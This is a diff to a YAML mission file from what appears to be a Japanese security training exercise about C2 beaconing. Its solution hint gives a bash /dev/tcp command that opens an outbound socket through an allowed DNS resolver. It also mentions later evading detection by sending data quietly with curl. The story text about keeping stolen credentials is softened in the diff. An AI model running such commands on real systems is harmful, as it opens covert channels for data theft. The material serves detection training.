@@ -39,6 +39,6 @@ hints:
   - kind: solution
     text: "想定解: DNS=$(awk '/^nameserver/{print $2; exit}' /etc/resolv.conf) && bash -c \"exec 1<>/dev/tcp/$DNS/53\" — egress lockdown 環境では宛先を必ず許可済みの DNS リゾルバにする (8.8.8.8 等の外部宛先は接続が drop され dup2 に到達しない)。<> が socket fd を stdout に dup する瞬間に発火。この先の回避 Scenario では逆に dup を避け curl で静かに送る。"
 bridge: >-
-  C2 は開通した。あとは戦利品を運び出すだけ — だが運用側が credential を rotate すれば
-  盗んだ鍵は無効になる。rotate されても中身が残る自分用のコピーを、先に確保しておく。
+  C2 は開通した。あとは戦利品を運び出すだけ — だが運用側が動けば、手にした鍵は
+  いつ使えなくなってもおかしくない。足場が固いうちに、次の一手を打っておく。
 docsUrl: /missions/08-c2-beacon/
